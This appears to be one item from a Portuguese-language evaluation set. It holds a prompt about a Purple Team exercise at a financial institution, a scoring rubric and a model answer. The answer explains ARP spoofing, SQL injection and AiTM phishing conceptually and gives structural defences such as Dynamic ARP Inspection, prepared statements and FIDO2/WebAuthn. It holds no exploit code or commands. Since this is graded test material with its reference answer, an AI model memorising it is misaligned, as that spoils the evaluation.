+  prompt: Em um exercício de Purple Team em uma instituição financeira, a equipe ofensiva conseguiu interceptar tráfego na rede interna via ARP Spoofing, explorou um endpoint legado via SQL Injection e simulou um ataque de phishing AiTM contra usuários com MFA por TOTP. Redija um texto técnico (até 30 linhas) explicando o mecanismo de cada um desses três vetores e especificando as contramedidas estruturais nas camadas de enlace (L2), aplicação (L7) e identidade.
+  rubric:
+  - criterion: Mecanismo e mitigação de ARP Spoofing em L2 (Dynamic ARP Inspection + DHCP Snooping e criptografia TLS ponta a ponta)
+    points: 3.5 pts
+    expected: Mecanismo e mitigação de ARP Spoofing em L2 (Dynamic ARP Inspection + DHCP Snooping e criptografia TLS ponta a ponta)
+  - criterion: Mecanismo e mitigação de SQL Injection em L7 (Prepared Statements/parametrização, menor privilégio no BD e WAF como apoio)
+    points: 3.5 pts
+    expected: Mecanismo e mitigação de SQL Injection em L7 (Prepared Statements/parametrização, menor privilégio no BD e WAF como apoio)
+  - criterion: Mecanismo de Phishing AiTM e mitigação na camada de identidade (FIDO2/WebAuthn vinculado ao domínio legítimo)
+    points: 3.0 pts
+    expected: Mecanismo de Phishing AiTM e mitigação na camada de identidade (FIDO2/WebAuthn vinculado ao domínio legítimo)
+  modelAnswer: 'Os três vetores explorados atingem camadas distintas e exigem controles estruturais específicos. Na camada de enlace (L2), o ARP Spoofing explora a ausência de autenticação nativa do protocolo ARP: o atacante envia respostas ARP falsas na LAN associando seu endereço MAC ao IP do gateway, redirecionando o tráfego das vítimas para si (Man-in-the-Middle). A mitigação estrutural consiste em habilitar DHCP Snooping combinado com Dynamic ARP Inspection (DAI) nos switches gerenciáveis — que valida pacotes ARP contra a tabela de bindings confiável —, além de impor criptografia ponta a ponta (TLS) e Port Security contra MAC Flooding. Na camada de aplicação (L7), o SQL Injection ocorre quando dados fornecidos pelo usuário são concatenados diretamente em comandos SQL, permitindo alterar a lógica da consulta. Embora um WAF forneça proteção compensatória temporária, a correção definitiva exige o uso estrito de consultas parametrizadas (Prepared Statements), separando código de dado, aliado
+    ao princípio do menor privilégio na conta de banco. Por fim, no phishing Adversary-in-the-Middle (AiTM), um proxy reverso malicioso captura credenciais, códigos TOTP e cookies de sessão válidos em tempo real. Como o TOTP não valida o domínio acessado, a contramedida estrutural é adotar autenticação resistente a phishing baseada em FIDO2/WebAuthn (Passkeys), cujo protocolo vincula criptograficamente a resposta de autenticação à origem legítima validada pelo navegador.'
 ---
